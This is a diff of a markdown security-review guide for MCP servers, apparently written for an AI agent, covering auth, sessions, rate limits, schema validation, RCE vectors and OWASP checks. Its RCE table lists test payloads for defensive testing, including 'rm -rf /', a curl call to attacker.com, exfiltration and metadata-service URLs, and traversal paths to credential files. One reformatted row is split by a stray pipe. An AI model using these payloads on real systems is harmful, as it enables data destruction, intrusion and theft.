@@ -15,6 +15,7 @@ description: |
 ## Process
 
 ### Step 1 — Classify the target
+
 - Check **MCP protocol version [2025-03-26](https://modelcontextprotocol.io/specification/2025-03-26) or later** (current: [2025-11-25](https://modelcontextprotocol.io/specification/2025-11-25)). Flag older versions as a finding but continue the review.
 - Determine whether the target is a **server** or **client**.
 - Classify transport as **network-exposed** or **local-only** using the transport reference below.
@@ -23,6 +24,7 @@ description: |
 **Completion criterion:** Target type, protocol status, and transport are identified.
 
 ### Step 2 — Filter false positives
+
 - Apply the **False Positive Filters** before opening findings.
 - Keep docs only when they describe the repo's own server behavior, deployment, transport, or auth posture.
 - For framework/SDK repositories, scope findings to the **default configuration** and **public API surface**.
@@ -30,6 +32,7 @@ description: |
 **Completion criterion:** Remaining evidence is in-scope code, repo-owned docs, or public API behavior.
 
 ### Step 3 — Check baseline controls
+
 - For **network-exposed servers**, check **MCP-01** through **MCP-05**.
 - For **local/STDIO servers**, do not mark baseline controls PASS/FAIL; give best-practice notes and continue to RCE review.
 - For **clients**, only review token/session handling explicitly visible in client code; do not apply the server baseline unless the user asks for client-side risk review.
@@ -37,6 +40,7 @@ description: |
 **Completion criterion:** Each applicable control has a supported status.
 
 ### Step 4 — Check RCE vectors
+
 - Review all 7 RCE vectors.
 - Mark each vector **SAFE**, **AT RISK**, or **N/A**.
 - Prefer direct evidence over inference; the RCE Vectors table below enumerates the patterns to look for.
@@ -44,6 +48,7 @@ description: |
 **Completion criterion:** Every relevant tool has an RCE result or explicit N/A.
 
 ### Step 5 — Check OWASP MCP Top 10
+
 - Evaluate all 10 OWASP risks below.
 - If a control from Step 3 already fully covers an OWASP risk, reference that result rather than re-checking.
 - For local/STDIO servers, mark network-dependent OWASP risks (MCP07, MCP09) as N/A.
@@ -52,6 +57,7 @@ description: |
 **Completion criterion:** All 10 OWASP risks have outcomes supported by observable evidence or referenced from Step 3.
 
 ### Step 6 — Report
+
 - Use the **Compliance Output Format** below.
 - Include file/line references in every justification.
 - Separate code findings from manual follow-ups.
@@ -62,6 +68,7 @@ description: |
 ## Reference
 
 ### Decision rules
+
 - **Network-exposed server:** Apply **all 5 controls**, then run RCE and requested OWASP checks.
 - **Local/STDIO server:** Give **best-practice guidance only** for the 5 controls; still run RCE because tool input can execute locally.
 - **Client:** Review received-token handling and refusal to trust server-provided session IDs; do not force server controls unless asked.
@@ -74,59 +81,62 @@ description: |
 
 **Network-exposed (enforce all controls):**
 
-| Pattern | Transport |
-|---|---|
-| `transport="http"` or `transport="sse"` | HTTP/SSE |
-| `StreamableHttpServerTransport` | HTTP (TS/JS) |
-| `SSEServerTransport` | SSE (TS/JS) |
-| `WithHttpTransport()` | HTTP (C#) |
-| `host="0.0.0.0"` | All-interfaces binding |
+| Pattern                                 | Transport                |
+| --------------------------------------- | ------------------------ |
+| `transport="http"` or `transport="sse"` | HTTP/SSE                 |
+| `StreamableHttpServerTransport`         | HTTP (TS/JS)             |
+| `SSEServerTransport`                    | SSE (TS/JS)              |
+| `WithHttpTransport()`                   | HTTP (C#)                |
+| `host="0.0.0.0"`                        | All-interfaces binding   |
 | Express `.listen(port)` with MCP routes | HTTP (default `0.0.0.0`) |
-| `EXPOSE` in Dockerfile + MCP server | Network-exposed |
+| `EXPOSE` in Dockerfile + MCP server     | Network-exposed          |
 
 **Local-only (best practices only):**
 
-| Pattern | Transport |
-|---|---|
-| `StdioServerTransport` | STDIO (TS/JS) |
-| `WithStdioServerTransport()` | STDIO (C#) |
-| `transport="stdio"` | STDIO |
-| `mcp.run()` with no args (Python FastMCP) | STDIO default |
+| Pattern                                          | Transport           |
+| ------------------------------------------------ | ------------------- |
+| `StdioServerTransport`                           | STDIO (TS/JS)       |
+| `WithStdioServerTransport()`                     | STDIO (C#)          |
+| `transport="stdio"`                              | STDIO               |
+| `mcp.run()` with no args (Python FastMCP)        | STDIO default       |
 | `.vscode/mcp.json` with `command` key and no URL | STDIO child process |
 
 **Host binding gotchas:**
 
-| Binding | Actual exposure |
-|---|---|
-| `host="0.0.0.0"` | 🔴 Network-exposed |
-| `host="127.0.0.1"` or `localhost` | 🟢 Local-only |
-| No explicit host (Express/Node) | 🔴 Defaults to `0.0.0.0` |
-| No explicit host (Python FastMCP) | 🟡 Depends on transport — verify |
-| Docker `ports: "8000:8000"` | 🔴 Network-exposed even if the process binds `127.0.0.1` inside the container |
+| Binding                           | Actual exposure                                                               |
+| --------------------------------- | ----------------------------------------------------------------------------- |
+| `host="0.0.0.0"`                  | 🔴 Network-exposed                                                            |
+| `host="127.0.0.1"` or `localhost` | 🟢 Local-only                                                                 |
+| No explicit host (Express/Node)   | 🔴 Defaults to `0.0.0.0`                                                      |
+| No explicit host (Python FastMCP) | 🟡 Depends on transport — verify                                              |
+| Docker `ports: "8000:8000"`       | 🔴 Network-exposed even if the process binds `127.0.0.1` inside the container |
 
 ### False Positive Filters
 
-| FP pattern | How to detect |
-|---|---|
-| `.github/skills/` templates | Path contains `.github/skills/` — skill template, not server code |
-| Vendored SDK / OSS copies | File defines `class FastMCP`, `class McpServer`, or path is in `node_modules/`, `vendor/` |
-| MCP client configs | `.vscode/mcp.json` with `inputs`/`servers` but no server code |
-| Documentation / tutorials | `.md`, `.rst` with code fences unrelated to the repo's own server |
-| Outbound-only auth libraries | `DefaultAzureCredential`, service account JSON, or similar used only for outbound auth |
+| FP pattern                   | How to detect                                                                             |
+| ---------------------------- | ----------------------------------------------------------------------------------------- |
+| `.github/skills/` templates  | Path contains `.github/skills/` — skill template, not server code                         |
+| Vendored SDK / OSS copies    | File defines `class FastMCP`, `class McpServer`, or path is in `node_modules/`, `vendor/` |
+| MCP client configs           | `.vscode/mcp.json` with `inputs`/`servers` but no server code                             |
+| Documentation / tutorials    | `.md`, `.rst` with code fences unrelated to the repo's own server                         |
+| Outbound-only auth libraries | `DefaultAzureCredential`, service account JSON, or similar used only for outbound auth    |
 
 Docs describing the repo's **own** server behavior, transport, auth posture, or deployment are **not** false positives.
 
 ## Controls Reference
 
 ### MCP-01 — Identity isolation
+
 **Scope:** Remote MCP servers
 
 **Condition**
+
 - Authenticate every inbound request with a trusted identity provider and enforce authorization at the server boundary; do not infer auth from session IDs, prior requests, or network location.
 - Use a **unique server-specific application identity** and audience/resource identifier; outbound calls use independently scoped service credentials or on-behalf-of flow where required, never the inbound token.
 - Unauthenticated discovery endpoints are allowed only for metadata-only OAuth/MCP bootstrapping: `/.well-known/oauth-protected-resource`, `/.well-known/oauth-authorization-server`, `/.well-known/openid-configuration`.
 
 **What to check**
+
 - Token validation and authorization middleware run on every MCP route; authorization distinguishes tool invoke, read-only, and admin operations if present.
 - Identity config shows a dedicated application/client/resource ID and audience; outbound clients acquire their own tokens and never copy inbound `Authorization`.
 - Discovery endpoints return metadata only and cannot execute tools or expose protected data.
@@ -134,19 +144,23 @@ Docs describing the repo's **own** server behavior, transport, auth posture, or 
 **Key pitfall:** Shared application identities or forwarded caller tokens break identity isolation and create confused-deputy paths.
 
 ### MCP-02 — Sessions
+
 **Scope:** Remote MCP servers that support sessions
 
 **Applicability**
+
 - No session identifiers issued or used anywhere → mark **N/A** (per-request auth is still required; see MCP-01).
 - Sessions managed by the transport/SDK (e.g., Streamable HTTP `Mcp-Session-Id`) but generation/binding not visible in source → mark **NEEDS INVESTIGATION**, not FAIL.
 - Session identifiers present in code → score **PASS/FAIL** against the conditions below.
 
 **Condition**
+
 - Authenticate and authorize **every** request; session state never substitutes for token validation.
 - Session IDs are opaque correlation/continuity tokens only; they do not grant privileges, encode authorization, or bypass auth.
 - Session IDs are CSPRNG-generated, unpredictable, bound to an authenticated context, and never embedded in URLs.
 
 **What to check**
+
 - Middleware validates tokens per request, not only when a session starts.
 - Authorization logic never trusts a session ID alone; loss or reuse of a session ID must not grant access.
 - Session creation uses random IDs (GUID v4/CSPRNG acceptable; sequential or time-based IDs are not).
@@ -154,38 +168,44 @@ Docs describing the repo's **own** server behavior, transport, auth posture, or 
 **Key pitfall:** Treating a session ID as a bearer credential turns a correlation token into authentication.
 
 ### MCP-03 — Rate limits
+
 **Scope:** MCP servers and tools
 
 **Condition**
+
 - Enforce rate limits and abuse protection on tool discovery and tool invocation.
 - Enforce limits **at the MCP server runtime**, not only at a gateway; partition by authenticated identity and by session where sessions exist.
 - Apply stricter limits to mutation-capable and high-cost tools; when limits are exceeded, fail closed with **HTTP 429** and **Retry-After** and do not execute the tool.
 
 **What to check**
+
 - Rate-limit middleware or equivalent is present on discovery and invocation endpoints in server code, not just in ingress or proxy config.
 - Limits are keyed by identity and session, with tighter budgets for write/high-cost operations.
 - Exceeded requests stop before backend action and return 429 with Retry-After.
 
 **Starting thresholds** (tune to actual load, downstream limits, and cost):
 
-| Tool type | Per-identity | Per-session | Notes |
-|---|---|---|---|
-| Read-only / listing | 100/min | 200/min | Lower if downstream APIs are sensitive |
-| Mutation / write | 10/min | 20/min | Stricter for state-changing ops |
-| High-cost compute | 5/min | 10/min | Cost-weighted; watch cloud spend |
-| Tool discovery | 30/min | 60/min | Prevents enumeration abuse |
+| Tool type           | Per-identity | Per-session | Notes                                  |
+| ------------------- | ------------ | ----------- | -------------------------------------- |
+| Read-only / listing | 100/min      | 200/min     | Lower if downstream APIs are sensitive |
+| Mutation / write    | 10/min       | 20/min      | Stricter for state-changing ops        |
+| High-cost compute   | 5/min        | 10/min      | Cost-weighted; watch cloud spend       |
+| Tool discovery      | 30/min       | 60/min      | Prevents enumeration abuse             |
 
 **Key pitfall:** Gateway-only throttling or one flat bucket leaves bypasses and under-protects expensive tools.
 
 ### MCP-04 — Schema validation
+
 **Scope:** MCP servers exposing tools with structured arguments
 
 **Condition**
+
 - Validate **all** tool arguments against explicit schemas **before execution**.
 - Schemas define types, required fields, enums, and bounds, and reject unspecified properties by default (`additionalProperties: false` or equivalent).
 - Validation runs server-side on every invocation; invalid input fails closed with a 400/MCP error and no backend action.
 
 **What to check**
+
 - Each tool descriptor has a schema covering types, required fields, enums, bounds, and property restrictions.
 - Validation occurs at the server boundary on every call, not only in clients, gateways, or downstream services.
 - Negative tests reject malformed input, extra properties, and bounds violations.
@@ -193,9 +213,11 @@ Docs describing the repo's **own** server behavior, transport, auth posture, or 
 **Key pitfall:** Allowing extra properties or client-only validation creates hidden attack surface and scope creep.
 
 ### MCP-05 — SDK-first
+
 **Scope:** Remote MCP servers
 
 **Condition**
+
 - Build remote MCP servers on an **official MCP SDK** for your server's language:
   - **Tier 1 (fully supported):** TypeScript (modelcontextprotocol/typescript-sdk), Python (modelcontextprotocol/python-sdk), C#/.NET (modelcontextprotocol/csharp-sdk), Go (modelcontextprotocol/go-sdk)
   - **Tier 2/3 (developing):** Java (modelcontextprotocol/java-sdk), Kotlin (modelcontextprotocol/kotlin-sdk), Rust (modelcontextprotocol/rust-sdk), Swift (modelcontextprotocol/swift-sdk), PHP (modelcontextprotocol/php-sdk), Ruby (modelcontextprotocol/ruby-sdk)
@@ -203,6 +225,7 @@ Docs describing the repo's **own** server behavior, transport, auth posture, or 
 - Keep the SDK current and patched, and verify which controls are automatic versus manual.
 
 **What to check**
+
 - Dependencies reference an official MCP SDK rather than a hand-rolled HTTP/SSE stack.
 - If no SDK is used, the repo contains direct evidence for auth/authz, sessions, rate limits, and schema validation.
 - Dependency pinning and update hygiene show the SDK is maintained.
@@ -211,15 +234,15 @@ Docs describing the repo's **own** server behavior, transport, auth posture, or 
 
 ## RCE Vectors
 
-| Vector | Dangerous code | Safe alternative | Test payload | CWE |
-|---|---|---|---|---|
-| Command injection | `exec("convert " + args.filename)`, `os.system(f"process {user_input}")`, `Process.Start("cmd", "/c " + toolArg)` | `execFile("convert", [args.filename])`, `subprocess.run(["process", user_input], shell=False)` | `; rm -rf /`, `$(curl attacker.com)`, `| net user` must be rejected or treated literally | CWE-78 |
-| Dynamic code evaluation | `eval(args.expression)`, `exec(tool_output)`, `new Function(args.code)()` | Sandboxed parser, AST-based evaluation, or predefined allowlist | `__import__('os').system('whoami')`, `require('child_process').exec('id')` must be rejected | CWE-94, CWE-95 |
-| Unsafe deserialization | `pickle.loads(user_data)`, `yaml.load(input, Loader=yaml.UnsafeLoader)`, `BinaryFormatter.Deserialize(stream)` | `yaml.safe_load()`, `JSON.parse()` plus schema validation; avoid binary formats for untrusted input | Crafted serialized payloads must be rejected or safely handled | CWE-502 |
-| Path traversal | `fs.readFile(args.path)` without validation, `open(user_path, 'w')` | Canonicalize and enforce an allowlisted base directory before read/write/execute | `../../../../etc/passwd`, `C:\Windows\System32\config\SAM`, `..\..\..\.env` must be rejected | CWE-22 |
-| SSTI | `Template(user_input).render()`, `Handlebars.compile(args.template)({data})` | Never use user input as template source; use predefined templates with parameters only | `{{7*7}}`, `${7*7}`, `<%= 7*7 %>` must not render `49` | CWE-1336 |
-| Dependency hijacking | Unpinned deps such as `"lodash": "^4.0.0"`; internal package names resolvable from public registries | Pin exact versions, keep lock files with integrity hashes, use trusted/scoped registries, verify signatures where available | `npm audit`, `pip audit`, or `dotnet list package --vulnerable`; review for CVEs and suspicious packages | CWE-829 |
-| SSRF | `requests.get(user_param)`, `fetch(user_input)`, `HttpClient.GetAsync(user_input)` | Allowlist schemes/domains, block RFC1918 and link-local targets, validate URLs before sending | `http://169.254.169.254/latest/meta-data/`, `http://localhost:8080/admin`, `http://attacker.com/?data=stolen` must be rejected | CWE-918 |
+| Vector                  | Dangerous code                                                                                                    | Safe alternative                                                                                                            | Test payload                                                                                                                   | CWE                                             |
+| ----------------------- | ----------------------------------------------------------------------------------------------------------------- | --------------------------------------------------------------------------------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------------------ | ----------------------------------------------- |
+| Command injection       | `exec("convert " + args.filename)`, `os.system(f"process {user_input}")`, `Process.Start("cmd", "/c " + toolArg)` | `execFile("convert", [args.filename])`, `subprocess.run(["process", user_input], shell=False)`                              | `; rm -rf /`, `$(curl attacker.com)`, `                                                                                        | net user` must be rejected or treated literally | CWE-78 |
+| Dynamic code evaluation | `eval(args.expression)`, `exec(tool_output)`, `new Function(args.code)()`                                         | Sandboxed parser, AST-based evaluation, or predefined allowlist                                                             | `__import__('os').system('whoami')`, `require('child_process').exec('id')` must be rejected                                    | CWE-94, CWE-95                                  |
+| Unsafe deserialization  | `pickle.loads(user_data)`, `yaml.load(input, Loader=yaml.UnsafeLoader)`, `BinaryFormatter.Deserialize(stream)`    | `yaml.safe_load()`, `JSON.parse()` plus schema validation; avoid binary formats for untrusted input                         | Crafted serialized payloads must be rejected or safely handled                                                                 | CWE-502                                         |
+| Path traversal          | `fs.readFile(args.path)` without validation, `open(user_path, 'w')`                                               | Canonicalize and enforce an allowlisted base directory before read/write/execute                                            | `../../../../etc/passwd`, `C:\Windows\System32\config\SAM`, `..\..\..\.env` must be rejected                                   | CWE-22                                          |
+| SSTI                    | `Template(user_input).render()`, `Handlebars.compile(args.template)({data})`                                      | Never use user input as template source; use predefined templates with parameters only                                      | `{{7*7}}`, `${7*7}`, `<%= 7*7 %>` must not render `49`                                                                         | CWE-1336                                        |
+| Dependency hijacking    | Unpinned deps such as `"lodash": "^4.0.0"`; internal package names resolvable from public registries              | Pin exact versions, keep lock files with integrity hashes, use trusted/scoped registries, verify signatures where available | `npm audit`, `pip audit`, or `dotnet list package --vulnerable`; review for CVEs and suspicious packages                       | CWE-829                                         |
+| SSRF                    | `requests.get(user_param)`, `fetch(user_input)`, `HttpClient.GetAsync(user_input)`                                | Allowlist schemes/domains, block RFC1918 and link-local targets, validate URLs before sending                               | `http://169.254.169.254/latest/meta-data/`, `http://localhost:8080/admin`, `http://attacker.com/?data=stolen` must be rejected | CWE-918                                         |
 
 ## OWASP MCP Top 10
 
@@ -269,47 +292,49 @@ In every summary table below, the **Justification** cell must cite specific file
 
 ### Control summary
 
-| Control | Name | Status | Justification |
-|---|---|---|---|
-| MCP-01 | Auth & Identity isolation | ✅ PASS / ❌ FAIL / ⚠️ NEEDS INVESTIGATION / N/A | … |
-| MCP-02 | Secure Session Management | … | … |
-| MCP-03 | Rate limiting & abuse protection | … | … |
-| MCP-04 | Input schema validation | … | … |
-| MCP-05 | Production SDK usage | … | … |
+| Control | Name                             | Status                                           | Justification |
+| ------- | -------------------------------- | ------------------------------------------------ | ------------- |
+| MCP-01  | Auth & Identity isolation        | ✅ PASS / ❌ FAIL / ⚠️ NEEDS INVESTIGATION / N/A | …             |
+| MCP-02  | Secure Session Management        | …                                                | …             |
+| MCP-03  | Rate limiting & abuse protection | …                                                | …             |
+| MCP-04  | Input schema validation          | …                                                | …             |
+| MCP-05  | Production SDK usage             | …                                                | …             |
 
 Use **PASS** only when the code clearly satisfies the control. Use **FAIL** when the violation is observable. Use **NEEDS INVESTIGATION** when compliance depends on deployment config, identity-provider state, logs, or other evidence not visible in source.
 
 ### RCE summary
 
-| Vector | Status | Justification |
-|---|---|---|
-| Command injection | SAFE / AT RISK / N/A | … |
-| Dynamic code evaluation | … | … |
-| Unsafe deserialization | … | … |
-| Path traversal | … | … |
-| SSTI | … | … |
-| Dependency hijacking | … | … |
-| SSRF | … | … |
+| Vector                  | Status               | Justification |
+| ----------------------- | -------------------- | ------------- |
+| Command injection       | SAFE / AT RISK / N/A | …             |
+| Dynamic code evaluation | …                    | …             |
+| Unsafe deserialization  | …                    | …             |
+| Path traversal          | …                    | …             |
+| SSTI                    | …                    | …             |
+| Dependency hijacking    | …                    | …             |
+| SSRF                    | …                    | …             |
 
 ### OWASP summary
 
-| Risk | Status | Justification |
-|---|---|---|
-| MCP01:2025 | ✅ PASS / ❌ FAIL / ⚠️ NEEDS INVESTIGATION | … |
-| MCP02:2025 | … | … |
-| MCP03:2025 | … | … |
-| MCP04:2025 | … | … |
-| MCP05:2025 | … | … |
-| MCP06:2025 | … | … |
-| MCP07:2025 | … | … |
-| MCP08:2025 | … | … |
-| MCP09:2025 | … | … |
-| MCP10:2025 | … | … |
+| Risk       | Status                                     | Justification |
+| ---------- | ------------------------------------------ | ------------- |
+| MCP01:2025 | ✅ PASS / ❌ FAIL / ⚠️ NEEDS INVESTIGATION | …             |
+| MCP02:2025 | …                                          | …             |
+| MCP03:2025 | …                                          | …             |
+| MCP04:2025 | …                                          | …             |
+| MCP05:2025 | …                                          | …             |
+| MCP06:2025 | …                                          | …             |
+| MCP07:2025 | …                                          | …             |
+| MCP08:2025 | …                                          | …             |
+| MCP09:2025 | …                                          | …             |
+| MCP10:2025 | …                                          | …             |
 
 ### Manual follow-ups
+
 List every check that could not be fully resolved from source code, specifying what artifact or access is needed to verify it.
 
 ## Exception process
+
 - **Document the gap:** Identify the unmet control, the exact deviation, residual risk, and any compensating controls.
 - **Get explicit approval:** Route the exception through security/release approval with an owner and an expiration or review date.
 - **Track and re-evaluate:** Record the approved exception with compliance results and revisit it on expiry or whenever the server, tools, traffic profile, or exposure changes.
